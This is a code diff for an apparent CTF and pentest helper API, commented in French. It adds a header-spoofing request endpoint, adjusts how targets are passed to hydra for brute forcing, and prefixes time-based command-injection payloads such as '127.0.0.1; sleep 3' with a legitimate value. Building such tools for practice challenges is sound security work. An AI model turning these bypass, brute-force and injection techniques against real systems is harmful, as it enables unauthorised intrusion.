@@ -145,6 +145,43 @@ async def scan(body: UrlBody):
     }
 
 
+class CustomRequestBody(BaseModel):
+    url: str
+    method: str = "GET"
+    data: str | None = None
+    cookie: str | None = None
+    headers: dict | None = None  # ex: {"X-Forwarded-For": "127.0.0.1", "User-Agent": "admin"}
+    via_caido: bool = False
+
+
+@router.post("/request")
+async def custom_request(body: CustomRequestBody):
+    """Envoie une requête avec des en-têtes personnalisés -- beaucoup de
+    challenges web basiques (contournement de restriction IP via
+    X-Forwarded-For, vérification de User-Agent, Referer, Authorization
+    Basic fait à la main...) ne se jouent QUE sur un en-tête, ce que
+    Recon/Analyser la page ne permettent pas de personnaliser."""
+    async with web_tools.make_client(body.via_caido) as client:
+        resp, elapsed, err = await web_tools.send_request(
+            client, body.url, body.method, body.data, body.headers, body.cookie
+        )
+    if err or resp is None:
+        raise HTTPException(400, f"requête échouée : {err}")
+    flags = re.findall(r"[A-Za-z0-9_]{2,15}\{[^{}\r\n]{2,160}\}", resp.text)
+    body_preview = resp.text[:3000]
+    return {
+        "verdict": f"Flag trouvé : {flags[0]}" if flags else
+                   f"Pas de flag en clair dans la réponse (statut {resp.status_code}) -- "
+                   "regarde body_preview/response_headers pour un indice (texte qui a changé, "
+                   "en-tête inhabituel...).",
+        "flag_candidates": flags,
+        "status": resp.status_code,
+        "elapsed": round(elapsed, 3),
+        "response_headers": dict(resp.headers),
+        "body_preview": body_preview,
+    }
+
+
 class FuzzBody(BaseModel):
     url: str  # doit contenir FUZZ
     wordlist_key: str = "dir-medium"
@@ -256,7 +293,15 @@ def hydra(body: HydraBody):
         cmd += ["-l", body.user]
     elif body.userlist:
         cmd += ["-L", body.userlist]
-    cmd += ["-P", pw, body.target, body.service] + body.extra_args
+    cmd += ["-P", pw]
+    # syntaxe moderne "module://host[:port]/chemin" (ex: http-get://host/path) :
+    # target porte déjà le module, un `service` séparé serait redondant/faux
+    # et ferait planter l'appel (hydra le prendrait pour un 2e target).
+    if "://" in body.target:
+        cmd += [body.target]
+    else:
+        cmd += [body.target, body.service]
+    cmd += body.extra_args
     r = run_cmd(cmd, timeout=300)
     return {"ok": r.ok, "stdout": r.stdout, "stderr": r.stderr}
 
@@ -410,19 +455,25 @@ async def lfi_test(body: ProbeBody):
 
 class CmdiBody(ProbeBody):
     delay: float = 3.0
+    base: str = "127.0.0.1"  # valeur légitime devant l'injection (ex: ping/host, chemin...)
+    # beaucoup de points d'injection de commande valident/utilisent la valeur
+    # (ex: "ping -c3 <ip>") et un payload seul sans préfixe valide ("; sleep 3")
+    # échoue silencieusement avant même d'atteindre l'exec -- vérifié en
+    # pratique sur root-me web-serveur/ch54 ("; sleep 3" seul: 0.02s, aucune
+    # injection ; "127.0.0.1; sleep 3": +3s, injection confirmée).
 
 
 @router.post("/cmdi/test")
 async def cmdi_test(body: CmdiBody):
     results = []
     async with web_tools.make_client(body.via_caido) as client:
-        # ligne de base (sans injection) pour comparer les temps
-        base_url = body.url_template.replace("{PAYLOAD}", "")
+        # ligne de base (valeur légitime seule, sans injection) pour comparer les temps
+        base_url = body.url_template.replace("{PAYLOAD}", body.base)
         _, baseline, _ = await web_tools.send_request(client, base_url, body.method,
-                                                        body.data_template.replace("{PAYLOAD}", "") if body.data_template else None,
+                                                        body.data_template.replace("{PAYLOAD}", body.base) if body.data_template else None,
                                                         body.headers, body.cookie)
         for tmpl in web_tools.CMDI_PAYLOADS_TIME:
-            payload = tmpl.format(d=int(body.delay))
+            payload = body.base + tmpl.format(d=int(body.delay))
             url = body.url_template.replace("{PAYLOAD}", payload)
             data = body.data_template.replace("{PAYLOAD}", payload) if body.data_template else None
             resp, elapsed, err = await web_tools.send_request(client, url, body.method, data, body.headers, body.cookie,
